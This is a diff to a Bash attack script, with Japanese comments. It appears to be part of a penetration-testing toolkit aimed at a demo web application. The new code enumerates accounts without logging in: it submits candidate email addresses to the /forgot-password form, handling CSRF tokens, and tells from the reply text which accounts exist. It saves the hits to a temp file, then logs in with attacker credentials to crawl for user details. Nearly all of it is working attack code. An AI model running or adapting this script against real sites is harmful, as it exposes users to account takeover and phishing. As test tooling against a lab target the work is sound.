@@ -1,33 +1,51 @@
 #!/bin/bash
 # フェーズ1: ユーザー列挙
-# 認証なし・あり両方で、クロールで発見したエンドポイントからユーザー情報を収集
+# Step1: /forgot-password のレスポンス差分でメールアドレスの存在を未認証で確認（ユーザー列挙脆弱性）
+#         存在する → "パスワードリセットリンクをメールで送信しました。"
+#         存在しない → "そのメールアドレスのアカウントは見つかりませんでした。"
+# Step2〜: ログイン後クロール＋連番スキャンでユーザー詳細を収集
 
 source "$(dirname "$0")/common.sh"
 
 log "=== ユーザー列挙 ==="
 
-# Step1: 認証なしでよくある公開エンドポイントを探す
-log "Step1: 認証なしでユーザー情報が取れるエンドポイントを探索..."
-CANDIDATE_PATHS=(
-    "/users" "/api/users" "/api/v1/users" "/members" "/people"
-    "/api/members" "/users.json" "/api/users.json"
+# Step1: パスワードリセットフォームでメールアドレスの存在確認（未認証・ユーザー列挙脆弱性）
+log "Step1: /forgot-password のレスポンス差分でメールアドレスを列挙（未認証）..."
+CANDIDATE_EMAILS=(
+    "hanako.tanaka@email.demo.nrkk.technology"
+    "jiro.suzuki@email.demo.nrkk.technology"
+    "taro.kanrisha@email.demo.nrkk.technology"
+    "nobody@email.demo.nrkk.technology"
+    "admin@email.demo.nrkk.technology"
+    "test@example.com"
 )
-FOUND_USER_PATHS=()
-for path in "${CANDIDATE_PATHS[@]}"; do
-    CODE=$(curl -s -o /dev/null -w "%{http_code}" "$BASE_URL$path")
-    if [ "$CODE" = "200" ]; then
-        ok "ユーザーエンドポイント発見（認証なし）: $path (HTTP $CODE)"
-        FOUND_USER_PATHS+=("$path")
-        # メールアドレスを抽出
-        EMAILS=$(curl -s "$BASE_URL$path" | grep -oP '[a-zA-Z0-9._%+-]+@[a-zA-Z0-9.-]+\.[a-zA-Z]{2,}' | sort -u)
-        [ -n "$EMAILS" ] && ok "メールアドレス発見:" && echo "$EMAILS"
+FOUND_EMAILS=()
+RESET_CSRF=$(curl -s -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL/forgot-password" \
+    | grep -oP 'name="_token" value="\K[^"]+' | head -1)
+
+for email in "${CANDIDATE_EMAILS[@]}"; do
+    BODY=$(curl -s -c "$COOKIE_JAR" -b "$COOKIE_JAR" \
+        -d "email=${email}&_token=${RESET_CSRF}" \
+        "$BASE_URL/forgot-password")
+    if echo "$BODY" | grep -q "送信しました"; then
+        ok "存在するアカウント: $email"
+        FOUND_EMAILS+=("$email")
+    elif echo "$BODY" | grep -q "見つかりませんでした"; then
+        warn "存在しないアカウント: $email"
+    else
+        warn "不明なレスポンス: $email"
     fi
-    sleep 0.2
+    # CSRFトークンは1リクエストごとに再取得
+    RESET_CSRF=$(curl -s -c "$COOKIE_JAR" -b "$COOKIE_JAR" "$BASE_URL/forgot-password" \
+        | grep -oP 'name="_token" value="\K[^"]+' | head -1)
+    sleep 0.3
 done
+ok "列挙完了: ${#FOUND_EMAILS[@]} 件のアカウントを発見"
+printf '%s\n' "${FOUND_EMAILS[@]}" > /tmp/found_emails.txt
 sleep_delay
 
 # Step2: ログインして認証済みクロールでユーザーURLを発見
-CREDS="${ATTACKER_CREDS:-user1@example.com:password}"
+CREDS="${ATTACKER_CREDS:-hanako.tanaka@email.demo.nrkk.technology:password}"
 EMAIL=$(echo "$CREDS" | cut -d: -f1)
 PASS=$(echo "$CREDS" | cut -d: -f2-)
 log "Step2: ログインしてサイトをクロール..."
